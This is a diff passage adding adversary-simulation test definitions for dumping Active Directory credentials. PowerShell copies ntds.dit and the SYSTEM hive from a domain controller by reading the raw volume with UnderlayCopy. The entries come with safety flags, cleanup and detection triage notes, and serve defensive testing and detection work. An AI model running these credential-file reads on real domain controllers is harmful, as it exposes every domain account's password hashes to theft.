+        if (-not (Get-Command Underlay-Copy -ErrorAction SilentlyContinue)) { Write-Error "UnderlayCopy did not load (blocked?)"; exit 1 }
+        Underlay-Copy -Mode MFT -SourceFile C:\Windows\NTDS\ntds.dit -DestinationFile "$d\ntds.dit"
+        Underlay-Copy -Mode MFT -SourceFile C:\Windows\System32\config\SYSTEM -DestinationFile "$d\SYSTEM_HIVE"
+        if (-not ((Test-Path "$d\ntds.dit") -and (Test-Path "$d\SYSTEM_HIVE"))) { exit 1 }
+        exit 0
+    success_criteria: ntds.dit and the SYSTEM hive are copied by reading the raw volume.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-ntds-underlay" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "C:\Windows\Temp\simtest-ntds-underlay")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy. PowerShell opening \\.\C: for raw reads (EDR raw disk access telemetry).'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+      - https://github.com/kfallahi/UnderlayCopy
+
+  - id: 443bdc67-9b41-4081-bf05-4565870c97ff
+    name: ntds.dit copied from raw volume extents found through file metadata (UnderlayCopy)
+    description: Copies ntds.dit and the SYSTEM hive by looking up where their data sits on disk and reading those
+      extents from the raw volume, bypassing the file locks.
+    source:
+      type: art
+      art_guid: c7be89f7-5d06-4321-9f90-8676a77e0502
+      art_name: Copy NTDS in low level NTFS acquisition via fsutil
+      changes: UnderlayCopy.ps1 comes from the hash-pinned manifest at the commit ART uses (ART downloads it at run
+        time); the copies go to a folder only administrators can read and are deleted in cleanup, which is verified;
+        success checks both files were written.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: underlaycopy
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+    execute:
+      shell: powershell
+      command: |
+        $d = "C:\Windows\Temp\simtest-ntds-underlay"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        icacls $d /inheritance:r /grant:r "BUILTIN\Administrators:(OI)(CI)F" "NT AUTHORITY\SYSTEM:(OI)(CI)F" | Out-Null
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:underlaycopy}")
+        if (-not (Get-Command Underlay-Copy -ErrorAction SilentlyContinue)) { Write-Error "UnderlayCopy did not load (blocked?)"; exit 1 }
+        Underlay-Copy -Mode Metadata -SourceFile C:\Windows\NTDS\ntds.dit -DestinationFile "$d\ntds.dit"
+        Underlay-Copy -Mode Metadata -SourceFile C:\Windows\System32\config\SYSTEM -DestinationFile "$d\SYSTEM_HIVE"
+        if (-not ((Test-Path "$d\ntds.dit") -and (Test-Path "$d\SYSTEM_HIVE"))) { exit 1 }
+        exit 0
+    success_criteria: ntds.dit and the SYSTEM hive are copied by reading the raw volume.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-ntds-underlay" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "C:\Windows\Temp\simtest-ntds-underlay")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy. PowerShell opening \\.\C: for raw reads (EDR raw disk access telemetry).'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+      - https://github.com/kfallahi/UnderlayCopy
